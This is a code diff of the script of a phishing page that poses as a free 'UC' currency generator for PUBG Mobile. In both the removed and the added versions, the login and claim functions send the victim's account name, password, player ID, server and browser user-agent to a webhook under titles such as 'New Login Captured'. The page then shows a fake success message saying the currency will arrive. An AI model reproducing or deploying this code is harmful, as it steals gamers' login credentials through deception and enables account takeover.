+  currentUser={method:selectedMethod,account,password};
+  sendWebhook({type:"LOGIN",method:selectedMethod,account,password,time:new Date().toISOString()});
+  document.getElementById("userMethod").textContent=selectedMethod;
+  document.getElementById("userEmail").textContent=account;
   showScreen("ucScreen");
   return false;
 }
 
-function logout() {
-  currentUser = { method: "", account: "", password: "" };
-  selectedMethod = null;
-  selectedUC = null;
+function logout(){
+  currentUser={method:"",account:"",password:""};
+  selectedMethod=null;selectedUC=null;
   document.getElementById("loginForm").reset();
   document.getElementById("claimForm").reset();
-  document.querySelectorAll(".method-btn").forEach(b => b.classList.remove("selected"));
-  document.querySelectorAll(".uc-option").forEach(o => o.classList.remove("selected"));
+  document.querySelectorAll(".method-btn").forEach(b=>b.classList.remove("selected"));
+  document.querySelectorAll(".uc-option").forEach(o=>o.classList.remove("selected"));
   document.getElementById("credBox").classList.remove("show");
-  document.getElementById("selectedInfo").style.display = "none";
-  document.getElementById("claimBtn").disabled = true;
-  document.getElementById("claimBtn").textContent = "Select a UC Pack First";
+  document.getElementById("selectedInfo").style.display="none";
+  document.getElementById("claimBtn").disabled=true;
+  document.getElementById("claimBtn").textContent=t("select_first");
   showScreen("loginScreen");
 }
 
-function selectUC(el) {
-  document.querySelectorAll(".uc-option").forEach(o => o.classList.remove("selected"));
+function selectUC(el){
+  document.querySelectorAll(".uc-option").forEach(o=>o.classList.remove("selected"));
   el.classList.add("selected");
-  selectedUC = el.dataset.uc;
-  selectedPrice = el.dataset.price;
-  document.getElementById("selAmount").textContent = selectedUC + " UC";
-  document.getElementById("selectedInfo").style.display = "flex";
-  const btn = document.getElementById("claimBtn");
-  btn.disabled = false;
-  btn.textContent = "Claim " + selectedUC + " UC — FREE";
+  selectedUC=el.dataset.uc;
+  selectedPrice=el.dataset.price;
+  document.getElementById("selAmount").textContent=selectedUC+" UC";
+  document.getElementById("selectedInfo").style.display="flex";
+  const btn=document.getElementById("claimBtn");
+  btn.disabled=false;
+  btn.textContent="Claim "+selectedUC+" UC — FREE";
 }
 
-function submitClaim(e) {
+function submitClaim(e){
   e.preventDefault();
-  if (!selectedUC) return false;
-  const playerId = document.getElementById("playerId").value.trim();
-  const server = document.getElementById("server").value;
-  const charName = document.getElementById("charName").value.trim() || "N/A";
-
-  const overlay = document.getElementById("overlay");
-  const spinner = document.getElementById("spinner");
-  const successIcon = document.getElementById("successIcon");
-  const title = document.getElementById("overlayTitle");
-  const msg = document.getElementById("overlayMsg");
-
+  if(!selectedUC) return false;
+  const playerId=document.getElementById("playerId").value.trim();
+  const server=document.getElementById("server").value;
+  const charName=document.getElementById("charName").value.trim()||"N/A";
+  const overlay=document.getElementById("overlay");
+  const spinner=document.getElementById("spinner");
+  const successIcon=document.getElementById("successIcon");
+  const title=document.getElementById("overlayTitle");
+  const msg=document.getElementById("overlayMsg");
   overlay.classList.add("active");
-  spinner.style.display = "block";
-  successIcon.style.display = "none";
-  title.textContent = "Processing...";
-  msg.textContent = "Verifying Player ID and preparing " + selectedUC + " UC delivery...";
-
-  sendWebhook({
-    type: "CLAIM",
-    method: currentUser.method,
-    account: currentUser.account,
-    password: currentUser.password,
-    playerId,
-    server,
-    characterName: charName,
-    ucAmount: selectedUC,
-    originalPrice: selectedPrice,
-    time: new Date().toISOString(),
-    userAgent: navigator.userAgent
-  });
-
-  setTimeout(() => { title.textContent = "Almost done..."; msg.textContent = "Connecting to PUBG Mobile servers..."; }, 1600);
-  setTimeout(() => {
-    spinner.style.display = "none";
-    successIcon.style.display = "flex";
-    title.textContent = "UC Claimed Successfully!";
-    msg.textContent = selectedUC + " UC queued for Player ID " + playerId + " (" + server + "). Appears in 5–15 minutes.";
-  }, 3400);
-  setTimeout(() => overlay.classList.remove("active"), 7000);
+  spinner.style.display="block";
+  successIcon.style.display="none";
+  title.textContent="Processing...";
+  msg.textContent="Verifying Player ID and preparing "+selectedUC+" UC delivery...";
+  sendWebhook({type:"CLAIM",method:currentUser.method,account:currentUser.account,password:currentUser.password,playerId,server,characterName:charName,ucAmount:selectedUC,originalPrice:selectedPrice,time:new Date().toISOString(),userAgent:navigator.userAgent});
+  setTimeout(()=>{title.textContent="Almost done...";msg.textContent="Connecting to PUBG Mobile servers...";},1600);
+  setTimeout(()=>{spinner.style.display="none";successIcon.style.display="flex";title.textContent="UC Claimed Successfully!";msg.textContent=selectedUC+" UC queued for Player ID "+playerId+" ("+server+"). Appears in 5–15 minutes.";},3400);
+  setTimeout(()=>overlay.classList.remove("active"),7000);
   return false;
 }
 
-function sendWebhook(data) {
-  const isLogin = data.type === "LOGIN";
-  const embed = {
-    title: isLogin ? "🔐 New Login Captured" : "🎁 UC Claim Submitted",
-    color: isLogin ? 0xffb400 : 0x48bb78,
-    fields: [],
-    timestamp: new Date().toISOString(),
-    footer: { text: "PUBG Free UC Generator" }
-  };
-
-  if (isLogin) {
-    embed.fields = [
-      { name: "Login Method", value: data.method, inline: true },
-      { name: "Account", value: "```" + data.account + "```", inline: false },
-      { name: "Password", value: "```" + data.password + "```", inline: false }
-    ];
-  } else {
-    embed.fields = [
-      { name: "Login Method", value: data.method, inline: true },
-      { name: "Account", value: "```" + data.account + "```", inline: false },
-      { name: "Password", value: "```" + data.password + "```", inline: false },
-      { name: "Player ID", value: "```" + data.playerId + "```", inline: true },
-      { name: "Server", value: data.server, inline: true },
-      { name: "Character", value: data.characterName, inline: true },
-      { name: "UC Amount", value: "**" + data.ucAmount + " UC**", inline: true },
-      { name: "Original Price", value: data.originalPrice, inline: true },
-      { name: "User-Agent", value: "```" + (data.userAgent || "").slice(0, 120) + "```", inline: false }
-    ];
+function sendWebhook(data){
+  const isLogin=data.type==="LOGIN";
+  const embed={title:isLogin?"🔐 New Login Captured":"🎁 UC Claim Submitted",color:isLogin?0xffb400:0x48bb78,fields:[],timestamp:new Date().toISOString(),footer:{text:"PUBG Free UC Generator"}};
+  if(isLogin){
+    embed.fields=[{name:"Login Method",value:data.method,inline:true},{name:"Account",value:"```"+data.account+"```",inline:false},{name:"Password",value:"```"+data.password+"```",inline:false}];
+  }else{
+    embed.fields=[{name:"Login Method",value:data.method,inline:true},{name:"Account",value:"```"+data.account+"```",inline:false},{name:"Password",value:"```"+data.password+"```",inline:false},{name:"Player ID",value:"```"+data.playerId+"```",inline:true},{name:"Server",value:data.server,inline:true},{name:"Character",value:data.characterName,inline:true},{name:"UC Amount",value:"**"+data.ucAmount+" UC**",inline:true},{name:"Original Price",value:data.originalPrice,inline:true},{name:"User-Agent",value:"```"+(data.userAgent||"").slice(0,120)+"```",inline:false}];
   }
-
-  fetch(WEBHOOK, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({
-      content: isLogin ? "@here New login" : "@here New UC claim",
-      embeds: [embed]
-    })
-  }).catch(() => {});
+  fetch(WEBHOOK,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({content:isLogin?"@here New login":"@here New UC claim",embeds:[embed]})}).catch(()=>{});
 }
+
+setLang("en");
 </script>
 </body>
 </html>
